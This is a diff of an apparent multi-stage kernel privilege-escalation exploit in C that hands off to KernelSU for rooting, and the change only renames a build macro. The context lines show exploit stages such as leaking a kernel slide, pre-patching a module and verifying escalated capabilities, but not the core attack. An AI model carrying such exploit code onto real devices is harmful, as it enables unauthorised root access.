@@ -2493,7 +2493,7 @@ static void child_final_stage(void) {
     setvbuf(stdout, NULL, _IONBF, 0);
     printf("CHILD_FINAL pid=%d uid=%u\n", (int)getpid(),
            (unsigned)getuid());
-#ifndef DITING_NO_KSU
+#ifndef NO_KSU
     ksu_child_stage();
 #endif
     /* Diagnostic: fork + exec one system binary with init-owned fds;
@@ -3526,7 +3526,7 @@ int main(int argc, char **argv) {
         return 1;
     printf("[+] stage 1/9 done: worker.func=%#llx slide=%#llx\n",
            worker, slide);
-#ifndef DITING_NO_KSU
+#ifndef NO_KSU
     printf("[*] === stage 1b/9: module pre-patch gate ===\n");
     setenv("KSUD_MODE", ksud_mode ? "late-load" : "finit_module", 1);
     if (ksu_preprepare_module(slide, syms) != 0) {
@@ -3772,7 +3772,7 @@ int main(int argc, char **argv) {
     printf("[+] stage 5/9 done: caps verified eff=%#llx bnd=%#llx\n",
            (unsigned long long)caps[0], (unsigned long long)caps[1]);
 
-#ifndef DITING_NO_KSU
+#ifndef NO_KSU
     printf("[*] === stage 6/9: KSU config handoff ===\n");
     /* 6. Hand the KSU stage its slide and symbol path; the command pipe
      *    is dead after the domain move, so it is a file. */
@@ -4248,7 +4248,7 @@ int main(int argc, char **argv) {
      *    opens cve99491.sh.out, so give it a larger window. */
     {
         int saw_final = 0;
-#ifdef DITING_NO_KSU
+#ifdef NO_KSU
         long dl = now_ms() + 30000;
 #else
         long dl = now_ms() + 180000;
@@ -4271,7 +4271,7 @@ int main(int argc, char **argv) {
             usleep(100000);
         }
         if (saw_final) {
-#ifdef DITING_NO_KSU
+#ifdef NO_KSU
             printf("[*] child final stage finished (ksu disabled)\n");
 #else
             printf("[*] child final stage finished (ksu enabled)\n");
